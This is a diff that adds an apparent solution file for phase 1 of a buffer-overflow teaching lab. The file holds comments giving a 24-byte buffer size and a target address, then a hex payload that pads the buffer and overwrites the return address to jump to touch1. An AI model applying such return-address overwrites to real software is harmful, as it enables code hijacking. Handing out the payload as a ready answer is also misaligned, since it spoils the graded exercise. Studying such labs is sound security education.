@@ -1,0 +1,8 @@
+/* Phase 1: Redirect to touch1 */
+/* Buffer size: 24 bytes (0x18) */
+/* touch1 address: 0x555555555b1b */
+
+00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+1b 5b 55 55 55 55 00 00
